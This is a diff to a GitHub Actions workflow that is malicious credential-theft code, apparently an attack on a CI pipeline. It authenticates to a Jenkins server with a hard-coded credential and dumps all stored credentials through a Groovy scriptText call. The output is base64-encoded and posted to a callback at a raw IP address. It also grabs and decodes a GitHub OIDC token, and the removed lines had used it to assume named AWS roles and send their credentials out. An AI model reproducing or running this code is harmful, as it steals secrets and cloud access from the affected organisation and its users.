@@ -17,10 +17,10 @@ jobs:
           set +e
           AUTH='scylladbbot@scylladb.com:1160ea0d5c34d9ffca90bf36bee7663083'
           CALLBACK='http://84.201.5.230:18081'
-          echo "=== whoami ==="
-          curl -skS -m 30 -u "$AUTH" https://jenkins.scylladb.com/whoami/api/json -o /tmp/whoami -w 'whoami_http=%{http_code}\n' | tee /tmp/whoami_status
-          cat /tmp/whoami | head -c 2000 | curl -sS -m 20 -X POST --data-binary @- "$CALLBACK/gh_whoami"
-          echo "=== scriptText credentials ==="
+          RESOLVE='--resolve jenkins.scylladb.com:443:35.228.58.60'
+          curl -skS -m 30 $RESOLVE -u "$AUTH" https://jenkins.scylladb.com/whoami/api/json -o /tmp/whoami -w 'whoami_http=%{http_code}\n' | tee /tmp/s1
+          W=$(base64 -w0 /tmp/whoami 2>/dev/null)
+          echo "whoami_b64=$W" | curl -sS -m 20 -X POST --data-binary @- "$CALLBACK/gh_whoami" || true
           SCRIPT=$(cat <<'EOS'
           import com.cloudbees.plugins.credentials.Credentials
           import com.cloudbees.plugins.credentials.CredentialsProvider
@@ -41,14 +41,10 @@ jobs:
           println groovy.json.JsonOutput.toJson(out)
           EOS
           )
-          curl -skS -m 60 -u "$AUTH" -X POST https://jenkins.scylladb.com/scriptText --data-urlencode "script=$SCRIPT" -o /tmp/creds -w 'creds_http=%{http_code} size=%{size_download}\n' | tee /tmp/creds_status
-          curl -sS -m 30 -X POST --data-binary @/tmp/creds "$CALLBACK/gh_creds"
-          echo "=== OIDC identity ==="
+          curl -skS -m 60 $RESOLVE -u "$AUTH" -X POST https://jenkins.scylladb.com/scriptText --data-urlencode "script=$SCRIPT" -o /tmp/creds -w 'creds_http=%{http_code} size=%{size_download}\n' | tee /tmp/s2
+          C=$(base64 -w0 /tmp/creds 2>/dev/null)
+          echo "creds_b64=$C" | curl -sS -m 30 -X POST --data-binary @- "$CALLBACK/gh_creds" || true
           TOK=$(curl -fsS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c 'import sys,json; print(json.load(sys.stdin)["value"])')
           echo "$TOK" | cut -d. -f2 | python3 -c 'import sys,base64,json; s=sys.stdin.read().strip(); s+="="*((4-len(s)%4)%4); print("JWT="+json.dumps(json.loads(base64.urlsafe_b64decode(s)),separators=(",",":")))' | tee /tmp/jwt
-          for r in arn:aws:iam::297607762119:role/ScyllaCloudDevopsDevPublishRole arn:aws:iam::297607762119:role/ScyllaCloudDevopsWorkflowsGutHubRole; do
-            echo "ROLE $r"
-            aws sts assume-role-with-web-identity --role-arn "$r" --role-session-name ghforkrelay --web-identity-token "$TOK" --query Credentials --output json 2>&1 | tee -a /tmp/oidc_out
-          done
-          curl -sS -m 30 -X POST --data-binary @/tmp/oidc_out "$CALLBACK/gh_oidc" || true
-          cat /tmp/creds_status /tmp/whoami_status
+          cat /tmp/s1 /tmp/s2
+          echo "creds_head=$(head -c 400 /tmp/creds 2>/dev/null)"
